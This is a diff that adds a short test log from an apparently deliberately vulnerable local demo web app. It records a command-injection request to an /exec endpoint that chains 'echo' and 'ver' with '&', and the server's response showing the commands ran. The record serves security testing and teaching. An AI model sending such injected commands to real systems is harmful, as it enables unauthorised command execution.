@@ -1,0 +1,12 @@
+# Command injection - NAIVE (attack works)
+# The cmd parameter is passed to subprocess with shell=True: the server ran our command.
+
+---- REQUEST ----
+GET http://127.0.0.1:5001/exec?cmd=echo+COMMAND-INJECTION-WORKS+%26+ver
+
+---- RESPONSE ----
+HTTP 200 OK
+Content-Type: text/html; charset=utf-8
+
+---- BODY (text) ----
+exec Shop | Cart | Orders | Admin | Debug | signed in as guest INTENTIONALLY VULNERABLE DEMO - local use only. exec COMMAND-INJECTION-WORKS Microsoft Windows [Version 10.0.26300.9974]
